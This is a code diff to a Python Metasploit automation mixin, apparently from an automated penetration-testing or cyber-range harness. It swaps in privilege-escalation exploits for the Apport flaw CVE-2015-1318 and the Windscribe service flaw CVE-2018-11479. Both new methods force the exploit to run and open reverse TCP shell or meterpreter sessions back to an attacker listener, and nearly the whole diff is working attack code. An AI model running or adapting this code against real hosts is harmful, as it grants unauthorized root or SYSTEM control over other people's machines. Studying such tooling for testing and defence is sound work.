@@ -107,22 +107,37 @@ class MsfModuleMixin:
 
         return self.get_session_id(result, rhost)
 
-    def privesc_docker_daemon(self, rhost: str, session_id: Any) -> str | None:
+    def privesc_apport(self, rhost: str, session_id: Any) -> str | None:
+        # CVE-2015-1318: a flaw in Apport's crash-forwarding, which failed to
+        # enter the crashing process's namespaces before reading its crash
+        # report, letting a local user coerce it into executing code as root. It
+        # affects the Apport that Ubuntu 14.04 shipped (2.14.1-0ubuntu3, before
+        # the 2.14.1-0ubuntu3.7 fix in USN-2574-1). The host is exploitable
+        # purely because this outdated Apport is installed, not because of any
+        # misconfiguration.
         result = self.run_module(
                         module_type = 'exploit',
-                        module_name = 'linux/local/docker_daemon_privilege_escalation',
-                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True, 'WritableDir': '/tmp'},
+                        module_name = 'linux/local/apport_abrt_chroot_priv_esc',
+                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True},
                         payload_name = 'linux/x64/shell/reverse_tcp',
                         payload_params = {'LHOST': self.lhost, 'LPORT': 8181},
                 )
 
         return self.get_session_id(result, rhost)
 
-    def privesc_service_permissions(self, rhost: str, session_id: Any) -> str | None:
+    def privesc_windscribe(self, rhost: str, session_id: Any) -> str | None:
+        # CVE-2018-11479: the Windscribe VPN client's WindscribeService runs as
+        # LocalSystem and exposes a named pipe (\\.\pipe\WindscribeService) that
+        # launches an attacker-supplied program without validating it, so any local
+        # user can run code as SYSTEM. It affects Windscribe before 1.82 (validated
+        # on 1.81.44); the host is exploitable purely because this outdated client
+        # is installed, not because of any misconfiguration. The module is x86-only,
+        # so it takes an x86 meterpreter payload, and it predates the
+        # AutoCheck/ForceExploit mixin, so SESSION is the only option it accepts.
         result = self.run_module(
                         module_type = 'exploit',
-                        module_name = 'windows/local/service_permissions',
-                        module_params = {'SESSION': session_id, 'AGGRESSIVE': False},
+                        module_name = 'windows/local/windscribe_windscribeservice_priv_esc',
+                        module_params = {'SESSION': session_id},
                         payload_name = 'windows/meterpreter/reverse_tcp',
                         payload_params = {'LHOST': self.lhost, 'LPORT': 8182},
                 )
